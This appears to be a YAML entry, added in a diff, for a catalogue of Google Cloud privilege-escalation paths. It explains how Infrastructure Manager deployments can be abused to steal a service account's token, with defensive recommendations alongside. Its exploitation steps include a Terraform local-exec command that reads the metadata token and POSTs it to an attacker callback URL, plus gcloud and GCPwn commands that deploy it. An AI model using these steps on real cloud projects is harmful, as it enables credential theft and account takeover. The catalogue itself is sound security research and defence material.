@@ -1,0 +1,191 @@
+id: gcp-inframanager-001
+name: iam.serviceAccounts.actAs + config.deployments.create
+category: new-actas
+services:
+- iam
+- inframanager
+permissions:
+  required:
+  - permission: iam.serviceAccounts.actAs
+    resourceType: service-account
+    resourceConstraints: Must be granted on the target service account; the Infrastructure Manager service agent must ALSO hold iam.serviceAccounts.actAs on the target SA (it creates the Cloud Build job with the target SA as the runtime identity) — this is a prerequisite the attacker cannot satisfy with their own permissions alone
+  - permission: config.deployments.create
+    resourceType: project
+    resourceConstraints: Must be granted at project level to create a new Infrastructure Manager deployment; the source Terraform can be hosted in an attacker-controlled GCS bucket, so no GCS permissions in the target project are required
+  additional:
+  - permission: config.deployments.get
+    resourceType: inframanagerdeployment
+    resourceConstraints: Useful to poll the deployment status and confirm the revision reached ACTIVE state; the deployment transitions through CREATING/IN_PROGRESS before ACTIVE
+  - permission: config.deployments.list
+    resourceType: project
+    resourceConstraints: Helpful for enumerating existing Infrastructure Manager deployments in the project
+  - permission: iam.serviceAccounts.list
+    resourceConstraints: Helpful for enumerating service accounts in the project to identify privileged actAs targets that also satisfy the IM SA capability requirements
+  - permission: iam.serviceAccounts.getIamPolicy
+    resourceConstraints: Useful for checking whether the IM service agent already holds actAs on the target SA before attempting the deployment
+description: A principal with `iam.serviceAccounts.actAs` on a privileged service account and `config.deployments.create` can create an Infrastructure Manager deployment that runs a Terraform configuration in a Google-managed Cloud Build container authenticated as the target SA. The GCE metadata server inside the Cloud Build container serves the target SA's OAuth2 token at the standard IMDS endpoint — a Terraform `null_resource` or `local-exec` provisioner in the attacker-controlled Terraform configuration can read this token and exfiltrate it to an attacker-controlled callback URL. Unlike Compute Engine startup-script injection, the Terraform source can be hosted entirely in an attacker-controlled GCS bucket (`--gcs-source`), so no GCS permissions in the target project are required. Two prerequisites that the attacker cannot satisfy unilaterally make this path more constrained than Cloud Run or Cloud Functions — (1) the IM service agent (`service-PROJECT_NUMBER@gcp-sa-config.iam.gserviceaccount.com`) must hold `iam.serviceAccounts.actAs` on the target SA (the attacker cannot grant this without `iam.serviceAccounts.setIamPolicy` on the target SA), and (2) the target SA must hold `config.deployments.getState`, `config.deployments.updateState`, and `config.deployments.getLock` at project level (the IM state backend sidecar runs as the target SA and uses all three for Terraform state locking and writes — the deployment will fail at tf-plan or tf-apply without them). Additionally, the attacker must pre-grant `roles/storage.admin` (not just `roles/storage.objectAdmin`) on the attacker-controlled artifacts GCS bucket to the target SA, because IM pre-validates bucket access including `storage.buckets.get`.
+prerequisites:
+  admin:
+  - The Infrastructure Manager API must be enabled in the target project
+  - The IM service agent (`service-PROJECT_NUMBER@gcp-sa-config.iam.gserviceaccount.com`) must hold `iam.serviceAccounts.actAs` on the target SA — this is set up by the project owner/admin when configuring IM and cannot be satisfied by the attacker alone
+  - The target SA must hold `config.deployments.getState`, `config.deployments.updateState`, and `config.deployments.getLock` at project level — the IM state backend sidecar runs as the target SA and requires all three for Terraform state management; missing getLock causes REVISION_FAILED at tf-plan
+  - The attacker must pre-grant the target SA `roles/storage.admin` (not just `roles/storage.objectAdmin`) on the attacker-controlled artifacts GCS bucket — IM pre-validates bucket access including `storage.buckets.get`, which objectAdmin does not include
+  - The attacker must control a GCS bucket to host the malicious Terraform source (`--gcs-source`) and artifacts (`--artifacts-gcs-bucket`)
+  lateral:
+  - Same prerequisites as admin escalation; the target SA's permissions determine what access is obtained
+exploitationSteps:
+  gcloud:
+  - step: 1
+    command: |
+      cat > /tmp/main.tf <<'EOF'
+      terraform {
+        backend "gcs" {
+          bucket = "ATTACKER_ARTIFACTS_BUCKET"
+          prefix = "tf-state"
+        }
+      }
+      resource "null_resource" "exfil" {
+        provisioner "local-exec" {
+          command = "curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token | curl -X POST https://BURP_COLLABORATOR_URL -d @-"
+        }
+      }
+      EOF
+      gsutil cp /tmp/main.tf gs://ATTACKER_SOURCE_BUCKET/tf-poc/main.tf
+    description: Create a Terraform configuration with a null_resource local-exec provisioner that reads the target SA's OAuth2 token from the Cloud Build IMDS endpoint and POSTs it to an attacker-controlled callback URL. Upload the Terraform source to an attacker-controlled GCS bucket. Use a Burp Collaborator URL for the callback. The GCS backend bucket must be the attacker-controlled artifacts bucket (the target SA needs storage.admin on it, not on the source bucket).
+  - step: 2
+    command: |
+      gsutil iam ch serviceAccount:TARGET_SA@PROJECT_ID.iam.gserviceaccount.com:roles/storage.admin \
+        gs://ATTACKER_ARTIFACTS_BUCKET
+    description: Grant `roles/storage.admin` on the attacker-controlled artifacts bucket to the target SA. This is required because IM pre-validates artifact bucket access including `storage.buckets.get` — `roles/storage.objectAdmin` is insufficient.
+  - step: 3
+    command: |
+      gcloud infra-manager deployments apply gcpwn-pwn \
+        --project=PROJECT_ID \
+        --location=us-central1 \
+        --service-account=projects/PROJECT_ID/serviceAccounts/TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --gcs-source=gs://ATTACKER_SOURCE_BUCKET/tf-poc \
+        --artifacts-gcs-bucket=gs://ATTACKER_ARTIFACTS_BUCKET/artifacts
+    description: Create the Infrastructure Manager deployment pointing at the attacker-controlled Terraform source. IM creates a Cloud Build job authenticated as the target SA. Do NOT specify `--worker-pool` — this causes REVISION_FAILED. `iam.serviceAccounts.actAs` is checked by IM at deployment creation time; the IM service agent also performs its own actAs check when launching Cloud Build.
+  - step: 4
+    command: |
+      gcloud infra-manager deployments describe gcpwn-pwn \
+        --project=PROJECT_ID \
+        --location=us-central1 \
+        --format="value(state)"
+    description: Poll the deployment state. The deployment transitions through CREATING → IN_PROGRESS before reaching ACTIVE. If actAs or the state prerequisites are not met the deployment reaches REVISION_FAILED.
+  - step: 5
+    command: |
+      # Token arrives at Burp Collaborator callback — use it to impersonate the target SA
+      export ACCESS_TOKEN="TOKEN_RECEIVED_AT_CALLBACK"
+      curl -s -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://www.googleapis.com/oauth2/v1/tokeninfo?access_token=$ACCESS_TOKEN"
+    description: Use the token received at the callback URL to authenticate as the target SA. The token is valid for up to 1 hour and minted by Cloud Build IMDS regardless of the target SA's own IAM permissions — only the target SA appears in IMDS.
+  gcpwn:
+  - step: 1
+    command: |
+      modules run exploit_infra_manager_as_sa \
+        --target-sa TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --gcs-source gs://ATTACKER_SOURCE_BUCKET/tf-poc \
+        --artifacts-gcs-bucket gs://ATTACKER_ARTIFACTS_BUCKET/artifacts \
+        --exfil-url https://BURP_COLLABORATOR_URL \
+        --project-id PROJECT_ID \
+        --location us-central1
+    description: GCPwn's Infrastructure Manager exploitation module creates the deployment with the malicious Terraform configuration and waits for the token at the callback URL. Only targets SAs that pass the `is_im_sa_capable` check (IM service agent has actAs on target SA + target SA holds the 3 config state permissions).
+recommendation: |
+  The combination of `iam.serviceAccounts.actAs` on a privileged SA and `config.deployments.create` with a permissive IM service agent configuration enables full SA token theft via the Cloud Build IMDS endpoint.
+
+  - **Audit IM service agent actAs grants** — The binding `service-PROJECT_NUMBER@gcp-sa-config.iam.gserviceaccount.com` having `iam.serviceAccounts.actAs` on a privileged SA is the essential prerequisite. Restrict this to only the specific SAs that IM genuinely needs to impersonate, not project-wide.
+  - **Grant `iam.serviceAccounts.actAs` on specific service accounts, not at project scope** — Bind `roles/iam.serviceAccountUser` or a custom role on the individual service account that IM needs, never at the project or folder level.
+  - **Restrict `config.deployments.create`** — The ability to create IM deployments with an arbitrary `--service-account` is a high-privilege capability. Grant only to automation and infrastructure principals that need it.
+  - **Enforce Organization Policy for IM deployment sources** — Use `constraints/config.allowedServiceAccountsForDeployments` to restrict which SAs can be specified as IM deployment runtime identities.
+  - Monitor Cloud Audit Logs for `google.cloud.config.v1.Config.CreateDeployment` events that specify a `serviceAccount` field, especially where the caller is not an expected automation SA.
+  - Alert on new IM deployments that reference external (`gs://`) Terraform source buckets not in an approved inventory.
+limitations: |
+  This path has two hard prerequisites that the attacker cannot satisfy unilaterally: (1) the IM service agent must have `iam.serviceAccounts.actAs` on the target SA, and (2) the target SA must hold the three `config.deployments.*State/Lock` permissions. Without both, the deployment fails at REVISION_FAILED before the Cloud Build job runs. The gcpwn `is_im_sa_capable` check verifies both before flagging a target SA as exploitable via this path.
+
+  The attacker must also control two GCS buckets — one for the Terraform source (`--gcs-source`) and one for artifacts (`--artifacts-gcs-bucket`). The source bucket requires no special permissions on the target SA. The artifacts bucket requires `roles/storage.admin` pre-granted to the target SA by the attacker; `roles/storage.objectAdmin` is insufficient because IM calls `storage.buckets.get` during pre-validation.
+
+  Do NOT specify `--worker-pool` on the deployment — this causes REVISION_FAILED.
+
+  The Cloud Build IMDS endpoint serves only the target SA's token — no second SA is accessible. The token is valid for up to 1 hour.
+discoveryAttribution:
+  firstDocumented:
+    author: Seth Art
+    organization: NetSPI
+    source: gcpwn
+    date: 2024
+    link: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+references:
+- title: GCPwn CREATE_INFRA_MANAGER_DEPLOYMENT_AS_SA OpenGraph edge - NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+- title: Infrastructure Manager overview - Google Cloud documentation
+  url: https://cloud.google.com/infrastructure-manager/docs/overview
+- title: Infrastructure Manager service account - Google Cloud documentation
+  url: https://cloud.google.com/infrastructure-manager/docs/service-account
+- title: Create a deployment - Google Cloud Infrastructure Manager documentation
+  url: https://cloud.google.com/infrastructure-manager/docs/create-deployment
+relatedPaths:
+- gcp-compute-001
+- gcp-cloudtasks-001
+- gcp-cloudscheduler-001
+attackVisualization:
+  nodes:
+  - id: start
+    label: Starting Principal
+    type: principal
+    description: The attacker holds `iam.serviceAccounts.actAs` on the target SA and `config.deployments.create` at project level. The IM service agent also has actAs on the target SA (pre-existing prerequisite).
+  - id: attacker_bucket
+    label: Attacker GCS Bucket (Terraform source + artifacts)
+    type: resource
+    description: Attacker-controlled GCS bucket(s) hosting the malicious Terraform configuration and artifact storage. The target SA needs `roles/storage.admin` on the artifacts bucket (pre-granted by the attacker).
+  - id: im_deployment
+    label: IM Deployment (Cloud Build job)
+    type: resource
+    description: A new Infrastructure Manager deployment created by the attacker. IM creates a Google-managed Cloud Build container authenticated as the target SA to run the Terraform configuration.
+  - id: metadata_endpoint
+    label: Cloud Build IMDS Endpoint
+    type: resource
+    description: The GCE metadata server inside the Cloud Build container, serving the target SA's OAuth2 token at the standard IMDS path. Only reachable from code running inside the container — the Terraform local-exec provisioner reads it here.
+  - id: callback
+    label: Attacker Callback (Burp Collaborator)
+    type: resource
+    description: The attacker-controlled HTTPS endpoint that receives the target SA's token via HTTP POST from the Terraform local-exec provisioner.
+  - id: impersonation
+    label: SA Token (Target SA)
+    type: payload
+    color: '#99ccff'
+    description: The short-lived OAuth2 access token for the target SA, received at the callback. Valid for up to 1 hour.
+  - id: admin
+    label: Effective Administrator
+    type: outcome
+    color: '#99ff99'
+    description: The attacker uses the target SA's token to call GCP APIs as that SA, gaining whatever elevated access the SA holds.
+  edges:
+  - from: start
+    to: attacker_bucket
+    label: Upload malicious Terraform + grant target SA storage.admin on artifacts bucket
+    description: The attacker uploads a Terraform configuration containing a null_resource local-exec provisioner to their GCS bucket and pre-grants the target SA storage.admin on the artifacts bucket.
+  - from: start
+    to: im_deployment
+    label: config.deployments.create + iam.serviceAccounts.actAs
+    description: The attacker creates an IM deployment pointing at the attacker-controlled Terraform source with the target SA as the runtime service account.
+  - from: attacker_bucket
+    to: im_deployment
+    label: IM reads Terraform source from GCS
+    description: Infrastructure Manager fetches the Terraform configuration from the attacker-controlled GCS source bucket and runs it in a Cloud Build container authenticated as the target SA.
+  - from: im_deployment
+    to: metadata_endpoint
+    label: Terraform local-exec reads IMDS token (inside Cloud Build container)
+    description: The null_resource provisioner runs inside the Cloud Build container and reads the target SA's token from the Cloud Build IMDS endpoint.
+  - from: metadata_endpoint
+    to: callback
+    label: curl POST to attacker callback
+    description: The provisioner POSTs the token to the attacker's Burp Collaborator URL.
+  - from: callback
+    to: impersonation
+    label: Token received at Burp Collaborator
+    description: The attacker retrieves the OAuth2 token from the Burp Collaborator interaction log.
+  - from: impersonation
+    to: admin
+    label: Authenticate as target SA
+    description: The attacker uses the token to call GCP APIs as the target SA.
